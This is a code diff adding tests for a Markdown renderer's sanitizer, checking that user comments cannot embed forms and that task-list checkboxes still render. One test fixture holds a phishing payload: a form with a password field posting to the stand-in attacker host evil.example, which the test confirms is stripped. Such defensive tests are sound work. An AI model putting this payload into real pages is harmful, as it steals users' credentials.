@@ -55,6 +55,28 @@ describe('renderMarkdown', () => {
         }
     });
 
+    it('drops a form so a comment cannot post what is typed to another site (CHT-2174)', () => {
+        const html = renderMarkdown(
+            '<form action="https://evil.example/" method="post"><input type="password" name="pw">'
+            + '<button>Sign in</button></form>'
+        );
+        expect(html).not.toContain('<form');
+        expect(html).not.toContain('evil.example');
+        expect(html).not.toMatch(/method=/);
+        // The contents stay visible as inert controls, outside any form.
+        document.body.innerHTML = `<div id="c">${html}</div>`;
+        try {
+            expect(document.querySelector('#c button').form).toBeNull();
+            expect(document.querySelector('#c input').form).toBeNull();
+        } finally {
+            document.body.innerHTML = '';
+        }
+    });
+
+    it('keeps task-list checkboxes (inputs outside a form)', () => {
+        expect(renderMarkdown('- [x] done')).toMatch(/<input[^>]*type="checkbox"/);
+    });
+
     it('markdown headings and links render without ids and keep their href', () => {
         const html = renderMarkdown('## Plan\n\nSee [docs](https://example.com/a#b).');
         expect(html).toContain('<h2>Plan</h2>');
